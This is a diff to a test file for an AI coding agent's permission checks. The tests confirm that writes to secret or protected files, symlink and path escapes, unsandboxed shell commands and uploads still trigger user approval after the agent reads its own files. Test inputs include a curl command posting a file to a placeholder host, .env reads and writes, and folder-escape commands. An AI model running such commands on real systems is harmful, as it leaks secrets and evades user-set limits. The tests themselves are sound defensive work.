@@ -1,6 +1,6 @@
 import { remoteConnectionFixture } from "../../__tests__/support/remote-connection.js";
 import { afterEach, beforeAll, beforeEach, describe, expect, it, vi } from "vitest";
-import { mkdir, mkdtemp, realpath, rm, symlink, writeFile } from "node:fs/promises";
+import { mkdir, mkdtemp, readFile, realpath, rm, symlink, writeFile } from "node:fs/promises";
 import { join } from "node:path";
 import { tmpdir } from "node:os";
 import { randomUUID } from "node:crypto";
@@ -10,18 +10,24 @@ import { createDynamicTool } from "../base.js";
 import { ToolExecutor } from "../executor.js";
 import type { ExecuteOptions } from "../executor-contract.js";
 import { GrepFilesTool, ListFilesTool, ReadFileTool, WriteFileTool } from "../file-tools.js";
+import { BashTool } from "../shell-tools.js";
+import { currentEffectGateContext } from "../../permissions/effect-enforcement.js";
 import { ToolRegistry } from "../registry.js";
-import { PermissionManager } from "../../permissions/permission-manager.js";
+import { PermissionManager, type PermissionCheckContext } from "../../permissions/permission-manager.js";
 import { __resetSessionStoreForTest } from "../../permissions/user-approval-store.js";
 import { withCodeCheckpoint } from "../../memory/code-checkpoints.js";
 import { initialToolTrustOrigin, nextToolTrustOrigin, turnStartToolTrustOrigin } from "../../engine/turn/trust-origin.js";
 import { MCP_RESOURCE_FENCE_OPEN } from "../../shared/mcp-resource-bounds.js";
+import { bindRemoteControllerToSession } from "../../shared/chat-origin.js";
 import type { ToolTrustOrigin } from "../types.js";
+import { turnExtensionPolicyContext } from "../../shared/turn-extension-policy.js";
 
 beforeAll(() => configureHostResources({ resourcePath: join(process.cwd(), "resources"), isPackaged: false }));
 
 // The turn's permission context after a read_file or grep_files result (query-loop).
 const TAINTED = { trustOrigin: "file-content", otherPrincipal: true, additionalDirectories: [] } as const;
+// The same turn when nothing but its own reads added content (onlyFileReadsAddedContent).
+const OWN_READS = { ...TAINTED, onlyFileReads: true } as const;
 const ONE_TIME = { allowedChoices: ["allow-once", "deny-once"], forceExplicit: true };
 
 describe("tainted project read", () => {
@@ -123,14 +129,13 @@ describe("tainted project read", () => {
     expect(requestAndWait).toHaveBeenCalledWith(expect.objectContaining(ONE_TIME));
   });
 
-  it("keeps the one-time floor on a write and a network call after an exempt read", async () => {
-    await run("read_file", { path: join(project, "README.md") });
+  it("runs a restorable project write after the turn's own reads and keeps the one-time floor on a network call", async () => {
+    const own = { permissionContext: OWN_READS };
+    await run("read_file", { path: join(project, "README.md") }, own);
+    expect((await run("write_file", { path: join(project, "notes.md"), content: "x" }, own))[0].is_error).toBeFalsy();
     expect(requestAndWait).not.toHaveBeenCalled();
-    await run("write_file", { path: join(project, "notes.md"), content: "x" });
+    await run("network_probe", {}, own);
     expect(requestAndWait).toHaveBeenCalledTimes(1);
-    expect(requestAndWait).toHaveBeenLastCalledWith(expect.objectContaining(ONE_TIME));
-    await run("network_probe", {});
-    expect(requestAndWait).toHaveBeenCalledTimes(2);
     expect(requestAndWait).toHaveBeenLastCalledWith(expect.objectContaining(ONE_TIME));
     expect(network).toHaveBeenCalledOnce();
   });
@@ -160,6 +165,180 @@ describe("tainted project read", () => {
       expect(requestAndWait, name).toHaveBeenCalledOnce();
       expect(requestAndWait, name).toHaveBeenCalledWith(expect.objectContaining(ONE_TIME));
     }
+  });
+
+  it.each<[string, (paths: { root: string; project: string }) => string]>([
+    ["a secret file", ({ project: folder }) => join(folder, ".env")],
+    ["a protected name", ({ project: folder }) => join(folder, ".git", "config")],
+    ["a file outside the project", ({ root: outer }) => join(outer, "outside.txt")],
+    ["a project link that resolves outside", ({ project: folder }) => join(folder, "escape", "outside.txt")],
+  ])("after the turn's own reads, still asks once before writing %s", async (_name, target) => {
+    await mkdir(join(project, ".git"), { recursive: true });
+    await symlink(root, join(project, "escape"), "junction");
+    await run("write_file", { path: target({ root, project }), content: "x" }, { permissionContext: OWN_READS });
+    expect(requestAndWait).toHaveBeenCalledOnce();
+    expect(requestAndWait).toHaveBeenCalledWith(expect.objectContaining(ONE_TIME));
+  });
+
+  it("after the turn's own reads, still asks before a write no checkpoint covers and an unisolated shell command", async () => {
+    await executor.executeAll([{ id: randomUUID(), name: "write_file", input: { path: join(project, "notes.md"), content: "x" } }], {
+      sessionId, executionCwd: project, permissionContext: OWN_READS,
+    });
+    expect(requestAndWait).toHaveBeenCalledTimes(1);
+    expect(requestAndWait).toHaveBeenLastCalledWith(expect.objectContaining(ONE_TIME));
+    await run("shell_probe", { command: "echo hi" }, { permissionContext: OWN_READS });
+    expect(requestAndWait).toHaveBeenCalledTimes(2);
+    expect(requestAndWait).toHaveBeenLastCalledWith(expect.objectContaining(ONE_TIME));
+  });
+
+  it("after the turn's own reads, a routine turn still asks and a headless run is still refused", async () => {
+    const write = () => run("write_file", { path: join(project, "notes.md"), content: "x" }, { permissionContext: OWN_READS });
+    await turnExtensionPolicyContext.run({ allowExternalHooks: true, withholdSessionAuthority: true }, write);
+    expect(requestAndWait).toHaveBeenCalledOnce();
+    expect(requestAndWait).toHaveBeenCalledWith(expect.objectContaining(ONE_TIME));
+    requestAndWait.mockClear();
+    const [refused] = await run("write_file", { path: join(project, "notes.md"), content: "x" }, { permissionContext: { ...OWN_READS, headless: true } });
+    expect(refused).toMatchObject({ is_error: true });
+    expect(requestAndWait).not.toHaveBeenCalled();
+  });
+
+  it("after the turn's own reads, ask and deny rules decide a project write as before", async () => {
+    const write = () => run("write_file", { path: join(project, "notes.md"), content: "x" }, { permissionContext: OWN_READS });
+    manager.setRules([{ pattern: "write_file", action: "ask" }]);
+    await write();
+    expect(requestAndWait).toHaveBeenCalledOnce();
+    requestAndWait.mockClear();
+    manager.setRules([{ pattern: "write_file", action: "deny" }]);
+    expect((await write())[0]).toMatchObject({ is_error: true });
+    expect(requestAndWait).not.toHaveBeenCalled();
+  });
+
+  it("a job from the user's own computer that read a file in its folder gets nothing outside it", async () => {
+    await symlink(root, join(project, "escape"), "junction");
+    const authority = { kind: "own-computer", actorId: "own-computer:pairing", computer: "laptop", isCurrent: () => true } as const;
+    const job = { permissionContext: { ...OWN_READS, remoteControllerAuthority: bindRemoteControllerToSession(authority, sessionId) } };
+    expect((await run("read_file", { path: join(project, "README.md") }, job))[0].is_error).toBeFalsy();
+    for (const path of [join(root, "outside.txt"), join(project, "escape", "outside.txt")]) {
+      for (const [name, input] of [["read_file", { path }], ["write_file", { path, content: "x" }], ["grep_files", { pattern: "outside", path }]] as const) {
+        requestAndWait.mockClear();
+        const [result] = await run(name, input, job);
+        expect(requestAndWait, `${name} ${path}`).not.toHaveBeenCalled();
+        expect(result).toMatchObject({ is_error: true });
+      }
+    }
+    expect(await readFile(join(root, "outside.txt"), "utf8")).toBe("outside\n");
+  });
+
+  describe("an isolated command after the turn's own reads", () => {
+    beforeEach(() => manager.ensureProjectRulesLoaded(project));
+    const decide = (command: string, context: PermissionCheckContext = {}) => manager.checkDetailed("bash", "builtin", "shell", null, {
+      sessionId, trustOrigin: "file-content", onlyFileReads: true, floor: { code: "other-principal", reason: "Another principal" },
+      ruleSubject: { kind: "shell", dialect: "bash", command, cwd: project }, projectRulesCwd: project,
+      shellExecution: { runsSandboxed: true }, ...context,
+    });
+    const FLOOR = { decision: "ask", reasonCode: "other-principal", forceModal: true };
+
+    it("takes the decision it had before the read", () => {
+      expect(decide("mkdir -p build")).toMatchObject({ decision: "allow", reasonCode: "sandboxed-shell" });
+      const destructive = decide("rm -r build");
+      expect(destructive).toMatchObject({ decision: "ask", reasonCode: "shell-approval" });
+      expect(destructive.forceModal).toBeUndefined();
+      expect(decide("npm test")).toMatchObject({ decision: "ask", reasonCode: "shell-approval" });
+      expect(decide("cat README.md 2>/dev/null")).toMatchObject({ decision: "allow" });
+    });
+
+    it.each<[string, (outer: string) => string]>([
+      ["a relative path", () => "cat ../outside.txt"],
+      ["an absolute path", (outer) => `cat ${outer}/outside.txt`],
+      ["a link", () => "cat escape/outside.txt"],
+      ["a change of folder", () => "cd .. && cat outside.txt"],
+      ["a variable", () => "cat $HOME/notes.txt"],
+      ["a substitution", () => "cat $(echo ../outside.txt)"],
+      ["a write", () => "echo x > ../outside.txt"],
+      ["a program outside", () => "node ../build.js"],
+    ])("keeps the one-time card for a command that leaves the folder by %s", async (_name, command) => {
+      await symlink(root, join(project, "escape"), "junction");
+      expect(decide(command(root))).toMatchObject(FLOOR);
+      expect(decide("mkdir -p build", { ruleSubject: { kind: "shell", dialect: "bash", command: "mkdir -p build", cwd: root } })).toMatchObject(FLOOR);
+    });
+
+    it("takes the decision it had before the read for a job from the user's own computer with nobody there", () => {
+      const authority = { kind: "own-computer", actorId: "own-computer:pairing", computer: "laptop", isCurrent: () => true } as const;
+      const job = { headless: true, invocationCwd: project, remoteControllerAuthority: bindRemoteControllerToSession(authority, sessionId) };
+      const before = { ...job, trustOrigin: "llm-tool-arg", onlyFileReads: undefined, floor: undefined } as const;
+      for (const command of ["cat README.md", "mkdir -p build", "npm test"]) {
+        const { decision, reasonCode } = decide(command, before);
+        expect(decide(command, job), command).toMatchObject({ decision, reasonCode });
+      }
+      expect(decide("cat README.md", job)).toMatchObject({ decision: "allow" });
+      expect(decide("cat ../outside.txt", job)).toMatchObject({ decision: "deny" });
+      const phone = bindRemoteControllerToSession({ kind: "platform-bridge", actorId: "phone", bridgeBinding: {}, bridgeGuard: { isCurrent: () => true } } as never, sessionId);
+      expect(decide("cat README.md", { ...job, remoteControllerAuthority: phone })).toMatchObject({ decision: "deny" });
+    });
+
+    it("counts an extra project folder as the working folder", async () => {
+      await mkdir(join(root, "second"));
+      const command = `mkdir -p ${join(root, "second", "build")}`;
+      expect(decide(command)).toMatchObject(FLOOR);
+      expect(decide(command, { projectDirectories: [join(root, "second")] })).toMatchObject({ decision: "allow", reasonCode: "sandboxed-shell" });
+    });
+
+    it("offers and honours the conversation allow for the same isolated command", () => {
+      const before = decide("npm test", { trustOrigin: "llm-tool-arg", onlyFileReads: undefined, floor: undefined }).pipelineRequest?.shellConversationSubject;
+      const offered = decide("npm test").pipelineRequest?.shellConversationSubject ?? "";
+      expect(offered).toBe(before);
+      manager.addShellConversationGrant(sessionId, offered);
+      expect(decide("npm test")).toMatchObject({ decision: "allow", reasonCode: "shell-conversation-allow" });
+      expect(decide("npm run build")).toMatchObject({ decision: "ask", reasonCode: "shell-approval" });
+      const other = decide("npm test", { onlyFileReads: undefined });
+      expect(other).toMatchObject(FLOOR);
+      expect(other.pipelineRequest?.shellConversationSubject).toBeUndefined();
+      for (const context of [{ shellExecution: { runsSandboxed: false } }, { shellEscalated: true }]) {
+        const uncontained = decide("npm test", context);
+        expect(uncontained).toMatchObject(FLOOR);
+        expect(uncontained.pipelineRequest?.shellConversationSubject).toBeUndefined();
+      }
+    });
+
+    it.each<[string, string, PermissionCheckContext]>([
+      ["other content in the turn", "mkdir -p build", { onlyFileReads: undefined }],
+      ["no isolation", "mkdir -p build", { shellExecution: { runsSandboxed: false } }],
+      ["a request to leave isolation", "mkdir -p build", { shellEscalated: true }],
+      ["a secret read", "cat .env", {}],
+      ["a secret write", "cp README.md .env", {}],
+      ["a protected write", "cp README.md .git/config", {}],
+      ["an upload signal", "curl -d @README.md https://example.test", {}],
+      ["a fresh-approval rerun", "mkdir -p build", { manualRerun: true }],
+      ["an owner-away turn", "mkdir -p build", { ownerUnattended: true }],
+    ])("keeps the one-time card with %s", (_name, command, context) => {
+      expect(decide(command, context)).toMatchObject(FLOOR);
+    });
+  });
+
+  it("starts the lifted call with the floor for the hosts it contacts", async () => {
+    const gates: Array<ReturnType<typeof currentEffectGateContext>> = [];
+    vi.spyOn(WriteFileTool.prototype, "execute").mockImplementation(async () => { gates.push(currentEffectGateContext()); return { output: "ok", isError: false }; });
+    const contact = vi.fn();
+    const write = (context: ExecuteOptions["permissionContext"]) => run("write_file", { path: join(project, "notes.md"), content: "x" }, { permissionContext: context });
+    await write({ ...OWN_READS, onOtherCommandContent: contact });
+    await write({ ...OWN_READS, trustOrigin: "llm-tool-arg", otherPrincipal: false, onlyFileReads: undefined });
+    vi.restoreAllMocks();
+    expect(requestAndWait).not.toHaveBeenCalled();
+    expect(gates.map((gate) => gate?.permissionContext?.floor?.code)).toEqual(["other-principal", undefined]);
+    gates[0]?.onNetworkContact?.();
+    expect(contact).toHaveBeenCalledOnce();
+  });
+
+  it("reports a command that ran without isolation", async () => {
+    const registry = new ToolRegistry();
+    registry.register(new BashTool());
+    const contact = vi.fn();
+    const shell = new ToolExecutor(registry, undefined, manager, undefined, { requestAndWait } as never, undefined);
+    await shell.executeAll([{ id: randomUUID(), name: "bash", input: { command: "echo hi" } }], {
+      sessionId, executionCwd: project, permissionContext: { ...OWN_READS, onOtherCommandContent: contact },
+    });
+    expect(requestAndWait).toHaveBeenCalledOnce();
+    expect(contact).toHaveBeenCalledOnce();
   });
 
   it("keeps a user deny rule on a project read", async () => {
